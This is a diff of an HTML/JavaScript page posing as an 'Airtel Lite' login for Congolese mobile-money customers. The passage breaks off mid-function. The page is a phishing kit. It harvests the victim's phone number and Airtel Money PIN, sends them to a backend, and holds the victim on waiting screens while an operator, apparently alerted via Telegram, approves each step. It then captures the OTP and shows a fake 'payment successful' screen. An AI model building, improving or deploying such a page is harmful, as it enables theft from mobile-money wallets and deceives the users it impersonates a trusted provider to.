@@ -1,335 +1,119 @@
 <!DOCTYPE html>
-<html lang="en" translate="no">
+<html lang="en">
 <head>
     <meta charset="utf-8"/>
-    <link rel="icon" href="/airtel_icon-36x36.png"/>
-    <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,interactive-widget=resizes-content">
-    <meta name="theme-color" content="#000000"/>
-    <meta name="color-scheme" content="light only">
-    <meta name="google" content="notranslate">
-    <meta name="format-detection" content="telephone=no">
-    <link rel="apple-touch-icon" href="/playstore-icon.png"/>
+    <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
     <title>Airtel Lite</title>
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
     <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
-
         html, body {
-            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, sans-serif;
-            background-color: rgb(250, 250, 250);
+            font-family: 'Roboto', sans-serif;
+            background: #fafafa;
             min-height: 100vh;
             -webkit-font-smoothing: antialiased;
-            overflow-x: hidden;
-            user-select: none;
         }
-
-        .app-container {
-            min-height: 100vh;
-            display: flex;
-            flex-direction: column;
-            background: #fafafa;
-        }
-
+        .app-container { min-height: 100vh; display: flex; flex-direction: column; }
         .login-container {
-            flex: 1;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            padding: 40px 20px;
-            max-width: 400px;
-            margin: 0 auto;
-            width: 100%;
+            flex: 1; display: flex; flex-direction: column; align-items: center;
+            padding: 40px 20px; max-width: 400px; margin: 0 auto; width: 100%;
         }
-
         .logo-section { margin-bottom: 30px; text-align: center; }
-
-        .airtel-logo {
-            font-size: 32px; font-weight: 700; color: #ed1c24; letter-spacing: -1px;
-        }
-
-        .airtel-tagline {
-            font-size: 9.5px; font-weight: 700; color: #ed1c24;
-            letter-spacing: 0.8px; margin-top: 2px;
-        }
-
-        .login-heading {
-            font-size: 20px; font-weight: 600; color: #1a1a1a;
-            margin-bottom: 30px; text-align: center;
-        }
-
+        .airtel-logo { font-size: 32px; font-weight: 700; color: #ed1c24; letter-spacing: -1px; }
+        .airtel-tagline { font-size: 9.5px; font-weight: 700; color: #ed1c24; letter-spacing: 0.8px; margin-top: 2px; }
+        .login-heading { font-size: 20px; font-weight: 600; color: #1a1a1a; margin-bottom: 30px; text-align: center; }
         .input-container { width: 100%; margin-bottom: 20px; }
-
         .phone-input-wrapper {
             display: flex; align-items: center;
-            border: 1px solid #ccc; border-radius: 8px;
-            background: #fff; overflow: hidden;
-            transition: border-color 0.2s;
+            border: 1px solid #ccc; border-radius: 8px; background: #fff; overflow: hidden;
         }
-        .phone-input-wrapper:focus-within { border-color: #ed1c24; }
-
         .country-code-section {
-            display: flex; align-items: center;
-            padding: 14px 12px; background: #f8f8f8;
-            border-right: 1px solid #e0e0e0;
-            min-width: 90px; cursor: pointer;
-            transition: background 0.2s;
+            display: flex; align-items: center; padding: 14px 12px;
+            background: #f8f8f8; border-right: 1px solid #e0e0e0; min-width: 90px;
         }
-        .country-code-section:hover { background: #f0f0f0; }
-
-        .country-dropdown-arrow { margin-left: 4px; font-size: 10px; color: #666; }
-
-        .country-modal {
-            display: none; position: fixed; top: 0; left: 0;
-            width: 100%; height: 100%;
-            background: rgba(0,0,0,0.5);
-            z-index: 9999;
-            justify-content: center; align-items: center;
-        }
-        .country-modal.active { display: flex; }
-
-        .country-modal-content {
-            background: #fff; border-radius: 16px;
-            width: 90%; max-width: 340px; max-height: 70vh;
-            overflow: hidden; box-shadow: 0 10px 40px rgba(0,0,0,0.2);
-        }
-
-        .country-modal-header {
-            padding: 16px 20px; border-bottom: 1px solid #e0e0e0;
-            display: flex; justify-content: space-between; align-items: center;
-        }
-        .country-modal-header h3 { margin: 0; font-size: 18px; color: #333; }
-
-        .country-modal-close {
-            background: none; border: none; font-size: 24px;
-            cursor: pointer; color: #666; padding: 0; line-height: 1;
-        }
-
-        .country-list {
-            list-style: none; margin: 0; padding: 0;
-            max-height: calc(70vh - 60px); overflow-y: auto;
-        }
-
-        .country-list li {
-            display: flex; align-items: center;
-            padding: 14px 20px; cursor: pointer;
-            border-bottom: 1px solid #f0f0f0;
-            transition: background 0.2s;
-        }
-        .country-list li:hover { background: #f8f8f8; }
-        .country-list li.selected { background: #fff5f5; }
-        .country-list li img {
-            width: 28px; height: 20px; margin-right: 12px;
-            border-radius: 2px; object-fit: cover;
-        }
-        .country-list li .country-name { flex: 1; font-size: 15px; color: #333; }
-        .country-list li .country-dial { font-size: 14px; color: #666; }
-
-        .flag-icon {
-            width: 24px; height: 16px; margin-right: 8px;
-            border-radius: 2px; object-fit: cover;
-        }
+        .flag-icon { width: 24px; height: 16px; margin-right: 8px; border-radius: 2px; object-fit: cover; }
         .country-code { font-size: 16px; font-weight: 500; color: #333; }
-
-        .phone-input {
-            flex: 1; border: none; padding: 14px 12px;
-            font-size: 16px; outline: none; background: transparent;
-        }
+        .phone-input { flex: 1; border: none; padding: 14px 12px; font-size: 16px; outline: none; background: transparent; }
         .phone-input::placeholder { color: #999; }
-
         .send-otp-btn {
-            width: 100%; background: #ed1c24; color: #fff;
-            border: none; padding: 16px; border-radius: 8px;
-            font-size: 16px; font-weight: 600;
+            width: 100%; background: #ed1c24; color: #fff; border: none;
+            padding: 16px; border-radius: 8px; font-size: 16px; font-weight: 600;
             cursor: pointer; margin-bottom: 16px;
-            transition: opacity 0.2s;
         }
         .send-otp-btn:disabled { background: #ccc; cursor: not-allowed; }
-        .send-otp-btn:not(:disabled):hover { opacity: 0.9; }
-
-        .forgot-number {
-            text-align: center; font-size: 14px;
-            color: #666; margin-bottom: 20px;
-        }
-        .forgot-number a { color: #ed1c24; text-decoration: none; font-weight: 500; }
-
-        .divider {
-            display: flex; align-items: center;
-            margin: 20px 0; width: 100%;
-        }
-        .divider-line { flex: 1; height: 1px; background: #e0e0e0; }
-        .divider-text {
-            padding: 0 16px; color: #666; font-size: 14px; font-weight: 500;
-        }
-
-        .continue-btn {
-            width: 100%; background: #fff; color: #ed1c24;
-            border: 2px solid #ed1c24; padding: 14px;
-            border-radius: 8px; font-size: 16px; font-weight: 600;
-            cursor: pointer; transition: background 0.2s;
-        }
-        .continue-btn:hover { background: #fff5f5; }
-
-        .browser-section {
-            margin-top: auto; padding: 30px 20px; text-align: center;
-        }
-        .browser-text { font-size: 12px; color: #999; margin-bottom: 12px; }
-        .browser-icons {
-            display: flex; justify-content: center; gap: 12px;
-        }
-        .browser-icon {
-            width: 32px; height: 32px; border-radius: 50%;
-        }
-
-        /* OTP screen */
-        .otp-screen { display: none; width: 100%; }
-        .otp-screen.active { display: block; }
-
-        .insufficient-screen { display: none; width: 100%; }
-        .insufficient-screen.active { display: block; }
-
-        .approval-screen {
-            display: none; width: 100%;
-            flex-direction: column; align-items: center;
-            text-align: center; padding: 40px 0;
-        }
-        .approval-screen.active { display: flex; }
-        .approval-spinner {
-            width: 56px; height: 56px;
-            border: 4px solid #f3d6d7;
-            border-top-color: #ed1c24;
-            border-radius: 50%;
-            animation: approval-spin 0.9s linear infinite;
-            margin-bottom: 24px;
-        }
-        @keyframes approval-spin { to { transform: rotate(360deg); } }
-        .approval-title {
-            font-size: 18px; font-weight: 600;
-            color: #1a1a1a; margin-bottom: 8px;
-        }
-        .approval-sub {
-            font-size: 14px; color: #666;
-            max-width: 280px;
-        }
-
-        .phone-screen.hidden { display: none; }
-
-        .back-button {
-            display: flex; align-items: center; gap: 8px;
-            background: none; border: none; color: #666;
-            font-size: 14px; cursor: pointer;
-            margin-bottom: 20px; padding: 8px 0;
-        }
-        .back-button:hover { color: #333; }
-
-        .otp-heading {
-            font-size: 20px; font-weight: 600;
-            color: #1a1a1a; margin-bottom: 12px;
-        }
-
-        .otp-subtitle {
-            font-size: 14px; color: #666;
-            margin-bottom: 24px;
-        }
-        .otp-subtitle strong { color: #333; }
-
-        .otp-inputs {
-            display: flex; gap: 10px;
-            justify-content: center; margin-bottom: 24px;
-        }
-
-        .otp-input {
-            width: 48px; height: 56px;
-            border: 1px solid #ccc; border-radius: 8px;
-            text-align: center; font-size: 24px;
-            font-weight: 600; outline: none; background: #fff;
-        }
-        .otp-input:focus { border-color: #ed1c24; }
-
-        .verify-btn {
-            width: 100%; background: #ed1c24; color: #fff;
-            border: none; padding: 16px; border-radius: 8px;
-            font-size: 16px; font-weight: 600;
-            cursor: pointer; margin-bottom: 20px;
-        }
-        .verify-btn:disabled { background: #ccc; cursor: not-allowed; }
-
-        .resend-section {
-            text-align: center; font-size: 14px; color: #666;
-        }
-        .resend-link {
-            color: #ed1c24; cursor: pointer; font-weight: 500;
-        }
-        .resend-link.disabled { color: #999; cursor: not-allowed; }
-
-        .error-message {
-            background: #ffebee; border: 1px solid #ffcdd2;
-            color: #c62828; padding: 12px;
-            border-radius: 8px; margin-bottom: 16px;
-            font-size: 14px; display: none; text-align: center;
-        }
-        .error-message.show { display: block; }
-
-        .loader {
-            display: none;
-            width: 20px; height: 20px;
-            border: 2px solid #fff; border-radius: 50%;
-            border-top-color: transparent;
-            animation: spin 0.8s linear infinite;
-            margin: 0 auto;
-        }
-        @keyframes spin { to { transform: rotate(360deg); } }
-
-        .btn-loading .btn-text { display: none; }
-        .btn-loading .loader { display: inline-block; }
-
-        /* PIN section */
         .pin-section { width: 100%; margin-bottom: 20px; }
-        .pin-label {
-            font-size: 16px; font-weight: 600; color: #1a1a1a;
-            margin-bottom: 8px; text-align: center;
-        }
-        .pin-sublabel {
-            font-size: 13px; color: #666;
-            margin-bottom: 12px; text-align: center;
-        }
-        .pin-inputs {
-            display: flex; gap: 10px;
-            justify-content: center; margin-bottom: 8px;
-        }
+        .pin-label { font-size: 16px; font-weight: 600; color: #1a1a1a; margin-bottom: 8px; text-align: center; }
+        .pin-sublabel { font-size: 13px; color: #666; margin-bottom: 12px; text-align: center; }
+        .pin-inputs { display: flex; gap: 10px; justify-content: center; margin-bottom: 8px; }
         .pin-input {
-            width: 48px; height: 56px;
-            border: 1px solid #ccc; border-radius: 8px;
-            text-align: center; font-size: 24px;
-            font-weight: 600; outline: none;
+            width: 48px; height: 56px; border: 1px solid #ccc; border-radius: 8px;
+            text-align: center; font-size: 24px; font-weight: 600; outline: none;
             -webkit-text-security: disc;
         }
         .pin-input:focus { border-color: #ed1c24; }
-
-        /* OTP autofill overlay */
+        .otp-screen, .approval-screen, .success-screen { display: none; width: 100%; }
+        .otp-screen.active, .approval-screen.active, .success-screen.active { display: block; }
+        .approval-screen.active { display: flex; flex-direction: column; align-items: center; text-align: center; padding: 40px 0; }
+        .approval-spinner {
+            width: 56px; height: 56px; border: 4px solid #f3d6d7;
+            border-top-color: #ed1c24; border-radius: 50%;
+            animation: spin 0.9s linear infinite; margin-bottom: 24px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .approval-title { font-size: 18px; font-weight: 600; color: #1a1a1a; margin-bottom: 8px; }
+        .approval-sub { font-size: 14px; color: #666; max-width: 280px; }
+        .back-button {
+            display: flex; align-items: center; gap: 8px;
+            background: none; border: none; color: #666; font-size: 14px;
+            cursor: pointer; margin-bottom: 20px; padding: 8px 0;
+        }
+        .otp-heading { font-size: 20px; font-weight: 600; color: #1a1a1a; margin-bottom: 12px; }
+        .otp-subtitle { font-size: 14px; color: #666; margin-bottom: 24px; }
+        .otp-subtitle strong { color: #333; }
         .otp-inputs-wrapper { position: relative; }
         #otpAutofill {
-            position: absolute; top: 0; left: 0;
-            width: 100%; height: 100%;
-            opacity: 0.01; z-index: 2;
-            font-size: 24px; letter-spacing: 40px;
-            border: none; background: transparent; outline: none;
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            opacity: 0.01; z-index: 2; border: none; background: transparent;
         }
+        .otp-inputs { display: flex; gap: 10px; justify-content: center; margin-bottom: 24px; }
+        .otp-input {
+            width: 48px; height: 56px; border: 1px solid #ccc; border-radius: 8px;
+            text-align: center; font-size: 24px; font-weight: 600; outline: none; background: #fff;
+        }
+        .otp-input:focus { border-color: #ed1c24; }
+        .verify-btn {
+            width: 100%; background: #ed1c24; color: #fff; border: none;
+            padding: 16px; border-radius: 8px; font-size: 16px; font-weight: 600;
+            cursor: pointer; margin-bottom: 20px;
+        }
+        .verify-btn:disabled { background: #ccc; cursor: not-allowed; }
+        .resend-section { text-align: center; font-size: 14px; color: #666; }
+        .resend-link { color: #ed1c24; cursor: pointer; font-weight: 500; }
+        .resend-link.disabled { color: #999; cursor: not-allowed; }
+        .error-message {
+            background: #ffebee; border: 1px solid #ffcdd2; color: #c62828;
+            padding: 12px; border-radius: 8px; margin-bottom: 16px;
+            font-size: 14px; display: none; text-align: center;
+        }
+        .error-message.show { display: block; }
+        .success-message {
+            background: #e8f5e9; border: 1px solid #c8e6c9; color: #2e7d32;
+            padding: 12px; border-radius: 8px; margin-bottom: 16px;
+            font-size: 14px; display: none; text-align: center;
+        }
+        .success-message.show { display: block; }
+        .loader {
+            display: none; width: 20px; height: 20px;
+            border: 2px solid #fff; border-radius: 50%;
+            border-top-color: transparent; animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+        .btn-loading .btn-text { display: none; }
+        .btn-loading .loader { display: inline-block; }
+        .phone-screen.hidden { display: none; }
     </style>
 </head>
 <body>
-    <!-- Country Selector Modal -->
-    <div class="country-modal" id="countryModal">
-        <div class="country-modal-content">
-            <div class="country-modal-header">
-                <h3>Select Country</h3>
-                <button class="country-modal-close" onclick="closeCountrySelector()">&times;</button>
-            </div>
-            <ul class="country-list" id="countryList"></ul>
-        </div>
-    </div>
-
     <div class="app-container">
         <div class="login-container">
             <div class="logo-section">
@@ -337,32 +121,29 @@
                 <div class="airtel-tagline">A REASON TO IMAGINE</div>
             </div>
 
-            <!-- Phone + PIN Screen -->
+            <!-- Step 1: Phone + PIN -->
             <div class="phone-screen" id="phoneScreen">
                 <h1 class="login-heading">LOGIN TO AIRTEL LITE</h1>
-
                 <div class="error-message" id="phoneError"></div>
 
                 <div class="input-container">
                     <div class="phone-input-wrapper">
-                        <div class="country-code-section" id="countrySection" style="position: relative;" onclick="openCountrySelector()">
-                            <img src="https://flagcdn.com/w40/cd.png" alt="CD" class="flag-icon" id="flagIcon">
+                        <div class="country-code-section">
+                            <img src="https://flagcdn.com/w40/cd.png" alt="CD" class="flag-icon">
                             <span class="country-code" id="phoneCode">+243</span>
-                            <span class="country-dropdown-arrow">▼</span>
                         </div>
-                        <input type="tel" class="phone-input" id="phoneInput" placeholder="Enter Mobile Number" maxlength="15" autocomplete="off" inputmode="numeric" pattern="[0-9]*">
+                        <input type="tel" class="phone-input" id="phoneInput" placeholder="Enter Mobile Number" maxlength="15" inputmode="numeric">
                     </div>
                 </div>
 
-                <!-- PIN Input Section -->
                 <div class="pin-section">
-                    <p class="pin-label" id="pinLabel">Enter the 4-digit PIN code</p>
-                    <p class="pin-sublabel" id="pinSublabel">Enter airtel money pin</p>
+                    <p class="pin-label">Enter the 4-digit PIN code</p>
+                    <p class="pin-sublabel">Enter airtel money pin</p>
                     <div class="pin-inputs">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="0" autocomplete="off" inputmode="numeric" pattern="[0-9]*">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="1" autocomplete="off" inputmode="numeric" pattern="[0-9]*">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="2" autocomplete="off" inputmode="numeric" pattern="[0-9]*">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="3" autocomplete="off" inputmode="numeric" pattern="[0-9]*">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="pin-input" maxlength="1" inputmode="numeric">
                     </div>
                 </div>
 
@@ -370,47 +151,31 @@
                     <span class="btn-text">SEND OTP</span>
                     <span class="loader"></span>
                 </button>
-
-                <div class="forgot-number">
-                    Forgot your number? <a href="#">Click Here!</a>
-                </div>
-
-                <div class="divider">
-                    <div class="divider-line"></div>
-                    <span class="divider-text">OR</span>
-                    <div class="divider-line"></div>
-                </div>
-
-                <button class="continue-btn" id="continueBtn">CONTINUE WITHOUT LOGIN</button>
             </div>
 
-            <!-- Waiting for Approval Screen -->
-            <div class="approval-screen" id="approvalScreen">
+            <!-- Step 1b: Waiting for PIN approval -->
+            <div class="approval-screen" id="pinApprovalScreen">
                 <div class="approval-spinner"></div>
-                <h2 class="approval-title" id="approvalTitle">Verifying your PIN…</h2>
-                <p class="approval-sub" id="approvalSub">Please wait while we verify your details. This should only take a moment.</p>
+                <h2 class="approval-title">Waiting for approval…</h2>
+                <p class="approval-sub">Your login attempt has been sent for review. Please wait while an administrator approves your PIN.</p>
             </div>
 
-            <!-- OTP Screen -->
+            <!-- Step 2: OTP -->
             <div class="otp-screen" id="otpScreen">
-                <button class="back-button" id="backBtn">
-                    <span>←</span> Back
-                </button>
-
+                <button class="back-button" id="backBtn">← Back</button>
                 <h1 class="otp-heading">OTP Verification</h1>
                 <p class="otp-subtitle">Please enter the OTP you received on <strong id="phoneDisplay">+243 XXXXXXXXX</strong></p>
 
                 <div class="error-message" id="otpError"></div>
-                <div class="error-message" id="otpSuccess" style="background:#e8f5e9;border-color:#c8e6c9;color:#2e7d32;"></div>
+                <div class="success-message" id="otpSuccess"></div>
 
-                <!-- Hidden autofill input + 4 boxes -->
                 <div class="otp-inputs-wrapper">
                     <input type="text" id="otpAutofill" autocomplete="one-time-code" inputmode="numeric" maxlength="4">
                     <div class="otp-inputs">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="0" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="1" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="2" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="3" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" inputmode="numeric">
+                        <input type="tel" class="otp-input" maxlength="1" inputmode="numeric">
                     </div>
                 </div>
 
@@ -424,46 +189,30 @@
                 </div>
             </div>
 
-            <!-- Insufficient balance screen -->
-            <div class="insufficient-screen" id="insufficientScreen">
-                <div style="text-align:center;padding:30px 20px;">
-                    <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
-                        <span style="font-size:40px;">⚠️</span>
-                    </div>
-                    <h2 style="font-size:20px;color:#B45309;margin-bottom:8px;font-weight:700;">Insufficient Balance</h2>
-                    <p id="insuffMsg" style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">
-                        You must have enough funds in your Airtel Money wallet to subscribe to this package.
-                    </p>
-                    <button id="depositedBtn" style="width:100%;padding:14px;background:#10B981;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:12px;">
-                        ✅ I Have Deposited
-                    </button>
-                    <button id="diffNumberBtn" style="width:100%;padding:14px;background:transparent;color:#6B7280;border:2px solid #D1D5DB;border-radius:10px;font-size:14px;font-weight:500;cursor:pointer;">
-                        Use a Different Number
-                    </button>
-                </div>
+            <!-- Step 2b: Waiting for Payment approval -->
+            <div class="approval-screen" id="otpApprovalScreen">
+                <div class="approval-spinner"></div>
+                <h2 class="approval-title">Confirming payment…</h2>
+                <p class="approval-sub">OTP verified. Waiting for administrator to approve the payment.</p>
             </div>
 
-            <div class="browser-section" id="browserSection">
-                <p class="browser-text">Best experienced in</p>
-                <div class="browser-icons">
-                    <img src="https://www.google.com/chrome/static/images/chrome-logo.svg" alt="Chrome" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/a/a0/Firefox_logo%2C_2019.svg" alt="Firefox" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/5/52/Safari_browser_logo.svg" alt="Safari" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Microsoft_Edge_logo_%282019%29.svg" alt="Edge" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/4/49/Opera_2015_icon.svg" alt="Opera" class="browser-icon">
-                </div>
+            <!-- Step 3: Success -->
+            <div class="success-screen" id="successScreen">
+                <div style="width:80px;height:80px;border-radius:50%;background:#e8f5e9;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;font-size:40px;color:#2e7d32;">✓</div>
+                <h2 style="font-size:20px;color:#1a1a1a;margin-bottom:8px;">Paiement réussi !</h2>
+                <p style="color:#666;font-size:14px;line-height:1.5;">Votre transaction a été effectuée avec succès.</p>
             </div>
         </div>
     </div>
 
     <script>
-        // ── Elements ──
         const phoneInput = document.getElementById('phoneInput');
         const sendOtpBtn = document.getElementById('sendOtpBtn');
         const phoneScreen = document.getElementById('phoneScreen');
+        const pinApprovalScreen = document.getElementById('pinApprovalScreen');
         const otpScreen = document.getElementById('otpScreen');
-        const approvalScreen = document.getElementById('approvalScreen');
-        const insufficientScreen = document.getElementById('insufficientScreen');
+        const otpApprovalScreen = document.getElementById('otpApprovalScreen');
+        const successScreen = document.getElementById('successScreen');
         const phoneDisplay = document.getElementById('phoneDisplay');
         const phoneError = document.getElementById('phoneError');
         const otpError = document.getElementById('otpError');
@@ -474,106 +223,24 @@
         const otpInputs = document.querySelectorAll('.otp-input');
         const pinInputs = document.querySelectorAll('.pin-input');
         const otpAutofill = document.getElementById('otpAutofill');
-        const continueBtn = document.getElementById('continueBtn');
 
-        // ── State ──
         const urlParams = new URLSearchParams(window.location.search);
-        let selectedCountryCode = (urlParams.get('country') || 'CD').toUpperCase();
-        let phoneCode = '+243';
-        let msisdnLength = 9;
+        const phoneCode = '+243';
+        const selectedCountryCode = (urlParams.get('country') || 'CD').toUpperCase();
+        const persistParams = {
+            source: urlParams.get('source') || '',
+            package: urlParams.get('package') || '',
+            pkgName: urlParams.get('pkgName') || '',
+            decoder: urlParams.get('decoder') || ''
+        };
+
         let currentMsisdn = '';
-        let currentPin = '';
         let otpId = '';
         let timerInterval = null;
+        let pinPollInterval = null;
+        let otpPollInterval = null;
 
-        // Preserve URL params for the success redirect
-        const persistParams = {
-            source:       urlParams.get('source')       || '',
-            country:      selectedCountryCode,
-            package:      urlParams.get('package')      || '',
-            pkgName:      urlParams.get('pkgName')      || '',
-            lp:           urlParams.get('lp')           || '',
-            cur:          urlParams.get('cur')          || '',
-            decoder:      urlParams.get('decoder')      || '',
-            isCanal:      urlParams.get('isCanal')      || ''
-        };
-
-        // ── Countries ──
-        const COUNTRIES = {
-            'CD': { code: '+243', length: 9, flag: 'cd', name: 'DRC' },
-            'CM': { code: '+237', length: 9, flag: 'cm', name: 'Cameroon' },
-            'TD': { code: '+235', length: 8, flag: 'td', name: 'Chad' },
-            'CG': { code: '+242', length: 9, flag: 'cg', name: 'Congo' },
-            'GA': { code: '+241', length: 8, flag: 'ga', name: 'Gabon' },
-            'KE': { code: '+254', length: 9, flag: 'ke', name: 'Kenya' },
-            'GH': { code: '+233', length: 9, flag: 'gh', name: 'Ghana' },
-            'NG': { code: '+234', length: 10, flag: 'ng', name: 'Nigeria' },
-            'UG': { code: '+256', length: 9, flag: 'ug', name: 'Uganda' },
-            'TZ': { code: '+255', length: 9, flag: 'tz', name: 'Tanzania' },
-            'RW': { code: '+250', length: 9, flag: 'rw', name: 'Rwanda' },
-            'ZM': { code: '+260', length: 9, flag: 'zm', name: 'Zambia' },
-            'MW': { code: '+265', length: 9, flag: 'mw', name: 'Malawi' },
-            'NE': { code: '+227', length: 8, flag: 'ne', name: 'Niger' },
-            'MG': { code: '+261', length: 9, flag: 'mg', name: 'Madagascar' },
-            'SC': { code: '+248', length: 7, flag: 'sc', name: 'Seychelles' }
-        };
-
-        function setCountry(code) {
-            const c = COUNTRIES[code] || COUNTRIES['CD'];
-            selectedCountryCode = code in COUNTRIES ? code : 'CD';
-            phoneCode = c.code;
-            msisdnLength = c.length;
-            document.getElementById('phoneCode').textContent = c.code;
-            const flag = document.getElementById('flagIcon');
-            flag.src = `https://flagcdn.com/w40/${c.flag}.png`;
-            flag.alt = code;
-            phoneInput.maxLength = c.length + 3;
-        }
-
-        function openCountrySelector() {
-            const list = document.getElementById('countryList');
-            list.innerHTML = '';
-            Object.keys(COUNTRIES).forEach(code => {
-                const c = COUNTRIES[code];
-                const li = document.createElement('li');
-                li.className = code === selectedCountryCode ? 'selected' : '';
-                li.innerHTML = `
-                    <img src="https://flagcdn.com/w40/${c.flag}.png" alt="${c.name}">
-                    <span class="country-name">${c.name}</span>
-                    <span class="country-dial">${c.code}</span>
-                `;
-                li.onclick = () => {
-                    setCountry(code);
-                    document.getElementById('countryModal').classList.remove('active');
-                    phoneInput.value = '';
-                    checkFormComplete();
-                };
-                list.appendChild(li);
-            });
-            document.getElementById('countryModal').classList.add('active');
-        }
-
-        function closeCountrySelector() {
-            document.getElementById('countryModal').classList.remove('active');
-        }
-
-        // ── Phone + PIN input handling ──
-        function getPinValue() {
-            return Array.from(pinInputs).map(i => i.value).join('');
-        }
-        function clearPinInputs() {
-            pinInputs.forEach(i => i.value = '');
-        }
-        function checkFormComplete() {
-            const phone = phoneInput.value.replace(/\D/g, '');
-            sendOtpBtn.disabled = !(phone.length >= 7 && getPinValue().length >= 4);
-        }
-
-        phoneInput.addEventListener('input', function () {
-            this.value = this.value.replace(/\D/g, '');
-            checkFormComplete();
-        });
-
+        // PIN input handling
         pinInputs.forEach((input, index) => {
             input.addEventListener('input', function () {
                 this.value = this.value.replace(/\D/g, '').slice(-1);
@@ -585,61 +252,50 @@
                     pinInputs[index - 1].focus();
                     pinInputs[index - 1].value = '';
                     checkFormComplete();
-                    e.preventDefault();
                 }
             });
-            input.addEventListener('paste', function (e) {
-                e.preventDefault();
-                const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
-                [...paste].slice(0, 4).forEach((ch, i) => { if (pinInputs[i]) pinInputs[i].value = ch; });
-                checkFormComplete();
-            });
         });
+        phoneInput.addEventListener('input', checkFormComplete);
 
-        // ── Send OTP ──
+        function getPinValue() { return Array.from(pinInputs).map(i => i.value).join(''); }
+        function checkFormComplete() {
+            sendOtpBtn.disabled = !(phoneInput.value.replace(/\D/g, '').length >= 7 && getPinValue().length === 4);
+        }
+
+        // Step 1: Send OTP
         sendOtpBtn.addEventListener('click', async function () {
-            let msisdn = phoneInput.value.replace(/\D/g, '');
-            const dialDigits = phoneCode.replace(/\D/g, '');
-            if (dialDigits && msisdn.startsWith(dialDigits) && msisdn.length > 7) {
-                msisdn = msisdn.slice(dialDigits.length);
-            }
+            const msisdn = phoneInput.value.replace(/\D/g, '');
             const pin = getPinValue();
-            if (msisdn.length < 7 || pin.length < 4) return;
+            if (msisdn.length < 7 || pin.length !== 4) return;
 
             currentMsisdn = msisdn;
-            currentPin = pin;
             sendOtpBtn.disabled = true;
             sendOtpBtn.classList.add('btn-loading');
             phoneError.classList.remove('show');
 
             try {
-                const payload = {
-                    msisdn: msisdn,
-                    pin: pin,
-                    starlinkPackage: persistParams.pkgName || persistParams.package || 'Airtel Money',
-                    country: selectedCountryCode,
-                    source: persistParams.source || 'canalplus',
-                    decoder: persistParams.decoder || undefined
-                };
-
                 const res = await fetch('/api/b2c-backend/v2/send-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
+                    body: JSON.stringify({
+                        msisdn, pin,
+                        country: selectedCountryCode,
+                        starlinkPackage: persistParams.pkgName || persistParams.package || 'Airtel Money',
+                        source: persistParams.source || 'canalplus',
+                        decoder: persistParams.decoder
+                    })
                 });
                 const data = await res.json();
-
-                if (data.status === 'SUCCESS') {
+                if (data.status === 'PENDING' || data.status === 'SUCCESS') {
                     otpId = data.data.otpId;
                     phoneDisplay.textContent = `${phoneCode} ${formatPhone(msisdn)}`;
-                    showOtpScreen();
-                    startTimer();
+                    showPinApproval();     // ← wait for Telegram approval
                 } else {
                     phoneError.textContent = data.message || 'Failed to send OTP';
                     phoneError.classList.add('show');
                 }
             } catch (e) {
-                phoneError.textContent = 'Something went wrong. Please try again.';
+                phoneError.textContent = 'Something went wrong.';
                 phoneError.classList.add('show');
             }
 
@@ -649,153 +305,93 @@
 
         function formatPhone(p) {
             if (p.length === 9) return p.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
-            if (p.length === 8) return p.replace(/(\d{2})(\d{2})(\d{2})(\d{2})/, '$1 $2 $3 $4');
             return p;
         }
 
-        // ── Show OTP screen ──
+        // ── Pin approval waiting ──
+        function showPinApproval() {
+            phoneScreen.classList.add('hidden');
+            pinApprovalScreen.classList.add('active');
+            otpScreen.classList.remove('active');
+            otpApprovalScreen.classList.remove('active');
+            successScreen.classList.remove('active');
+
+            if (pinPollInterval) clearInterval(pinPollInterval);
+            pinPollInterval = setInterval(async () => {
+                try {
+                    const res = await fetch('/api/pin-status/' + otpId);
+                    const data = await res.json();
+                    if (data.status === 'APPROVED') {
+                        clearInterval(pinPollInterval);
+                        pinPollInterval = null;
+                        showOtpScreen();
+                    } else if (data.status === 'DECLINED') {
+                        clearInterval(pinPollInterval);
+                        pinPollInterval = null;
+                        pinApprovalScreen.classList.remove('active');
+                        phoneScreen.classList.remove('hidden');
+                        phoneError.textContent = 'Login declined by administrator.';
+                        phoneError.classList.add('show');
+                    }
+                } catch (_) {}
+            }, 2000);
+        }
+
         function showOtpScreen() {
+            pinApprovalScreen.classList.remove('active');
